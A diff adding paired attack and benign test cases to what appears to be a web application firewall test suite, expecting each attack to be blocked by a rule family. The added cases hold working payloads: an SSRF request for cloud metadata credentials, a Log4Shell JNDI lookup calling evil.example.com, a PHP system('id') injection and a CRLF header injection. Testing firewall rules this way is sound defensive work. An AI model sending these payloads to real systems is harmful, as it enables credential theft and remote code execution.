@@ -173,3 +173,103 @@ cases:
           content_type: "image/png"
     expect:
       blocked: false
+
+  # --- SSRF to cloud metadata (T1552.005) ------------------------------------
+  - id: ssrf-cloud-metadata
+    attack: true
+    technique: T1552.005
+    desc: SSRF reaching the cloud instance metadata endpoint to steal credentials
+    request:
+      method: GET
+      path: /
+      params:
+        url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/"
+    expect:
+      blocked: true
+      rule_prefix: "934"
+
+  - id: benign-image-fetch
+    attack: false
+    desc: Server-side fetch of a normal external asset
+    request:
+      method: GET
+      path: /
+      params:
+        url: "https://cdn.example.com/img/logo.png"
+    expect:
+      blocked: false
+
+  # --- Log4Shell / JNDI injection (T1190) ------------------------------------
+  - id: log4shell-jndi-header
+    attack: true
+    technique: T1190
+    desc: JNDI lookup string smuggled through a request header
+    request:
+      method: GET
+      path: /
+      headers:
+        X-Api-Version: "${jndi:ldap://evil.example.com/a}"
+    expect:
+      blocked: true
+      rule_prefix: "944"
+
+  - id: benign-version-header
+    attack: false
+    desc: Ordinary version header
+    request:
+      method: GET
+      path: /
+      headers:
+        X-Api-Version: "2.1.0"
+    expect:
+      blocked: false
+
+  # --- Server-side PHP code injection (T1190) --------------------------------
+  - id: php-code-injection
+    attack: true
+    technique: T1190
+    desc: PHP code smuggled into a parameter
+    request:
+      method: GET
+      path: /
+      params:
+        data: "<?php system('id'); ?>"
+    expect:
+      blocked: true
+      rule_prefix: "933"
+
+  - id: benign-render-text
+    attack: false
+    desc: Plain text to render
+    request:
+      method: GET
+      path: /
+      params:
+        data: "hello world, please render this"
+    expect:
+      blocked: false
+
+  # --- HTTP response splitting / CRLF injection (T1190) ----------------------
+  - id: crlf-response-splitting
+    attack: true
+    technique: T1190
+    desc: CRLF in a redirect parameter to inject a header
+    request:
+      method: GET
+      path: /
+      params:
+        redir: "/\r\nSet-Cookie: session=hijacked"
+    expect:
+      blocked: true
+      rule_prefix: "921"
+
+  - id: benign-redirect
+    attack: false
+    desc: Normal relative redirect target
+    request:
+      method: GET
+      path: /
+      params:
+        redir: "/account/settings"
+    expect:
+      blocked: false
